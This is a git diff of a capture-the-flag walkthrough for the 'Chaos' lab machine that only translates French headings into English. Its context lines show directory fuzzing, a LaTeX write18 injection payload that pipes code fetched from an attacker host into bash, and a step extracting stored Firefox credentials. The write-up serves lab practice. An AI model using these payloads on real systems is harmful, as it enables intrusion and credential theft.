@@ -104,7 +104,7 @@ Direct access via IP is blocked. We therefore add the `chaos.htb` domain in `/et
 
 <figure><img src="../../../.gitbook/assets/{1596CF3F-80BE-4E63-9C8F-A27BB29D593A}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Fuzzing des Directoires**
+#### **Directory Fuzzing**
 
 ```bash
 gobuster dir -u http://chaos.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 -r
@@ -243,7 +243,7 @@ We inject:
 
 <figure><img src="../../../.gitbook/assets/{7650F86A-4514-4582-B2BE-61E6B10C4C49}.png" alt=""><figcaption></figcaption></figure>
 
-### **Exploitation RCE via LaTeX**
+### **LaTeX RCE Exploitation**
 
 We execute a `id` command via:
 
@@ -279,7 +279,7 @@ We launch a web server:
 python3 -m http.server 80
 ```
 
-Injection du payload :
+Payload injection:
 
 ```latex
 /immediate/write18{curl http://10.10.14.61 | bash > output}
@@ -325,7 +325,7 @@ We get access to a full shell and recover `user.txt`.
 
 <figure><img src="../../../.gitbook/assets/{98F8D35D-EB11-44D9-9471-3B2812FC3AE2}.png" alt="" width="449"><figcaption></figcaption></figure>
 
-## **Extraction des Credentials Firefox**
+## **Firefox Credential Extraction**
 
 In the `.mozilla` folder of Ayush we find `key4.db` and `logins.json`.
 
